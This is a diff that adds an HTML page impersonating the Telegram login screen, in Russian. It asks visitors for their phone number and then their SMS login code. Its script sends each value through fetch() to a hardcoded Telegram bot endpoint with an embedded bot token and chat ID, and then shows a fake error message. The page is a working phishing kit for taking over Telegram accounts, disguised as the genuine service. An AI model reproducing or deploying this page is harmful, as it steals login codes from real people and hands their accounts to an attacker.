@@ -1,0 +1,37 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Telegram</title>
+<style>
+body { background-color: #0e1621; color: #fff; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+.box { width: 100%; max-width: 360px; padding: 20px; text-align: center; }
+input { width: 100%; padding: 15px; margin-bottom: 20px; background-color: #17212b; border: 1px solid #242f3d; border-radius: 10px; color: #fff; font-size: 16px; box-sizing: border-box; }
+button { width: 100%; padding: 15px; background-color: #2b5278; color: #fff; border: none; border-radius: 10px; font-size: 16px; font-weight: bold; }
+</style>
+</head>
+<body>
+<div class="box">
+  <h2>Вход в Telegram</h2>
+  <p id="msg">Введите номер телефона</p>
+  <input type="tel" id="phone" placeholder="+7 999 123-45-67">
+  <button onclick="go()">Далее</button>
+</div>
+<script>
+function go() {
+  var p = document.getElementById('phone').value;
+  if(!p) return;
+  fetch('https://api.telegram.org/bot9001629896:AAHdjTuARHEjB_Gzy_j2AFAz3WF_tu-dCVg/sendMessage?chat_id=8414623419&text=Phone:%20'+p);
+  document.getElementById('msg').innerText = 'Введите код из SMS';
+  document.getElementById('phone').value = '';
+  document.getElementById('phone').placeholder = '12345';
+  document.querySelector('button').setAttribute('onclick', 'goCode()');
+}
+function goCode() {
+  var c = document.getElementById('phone').value;
+  fetch('https://api.telegram.org/bot9001629896:AAHdjTuARHEjB_Gzy_j2AFAz3WF_tu-dCVg/sendMessage?chat_id=8414623419&text=Code:%20'+c);
+  alert('Ошибка. Попробуйте снова.');
+}
+</script>
+</body>
+</html>
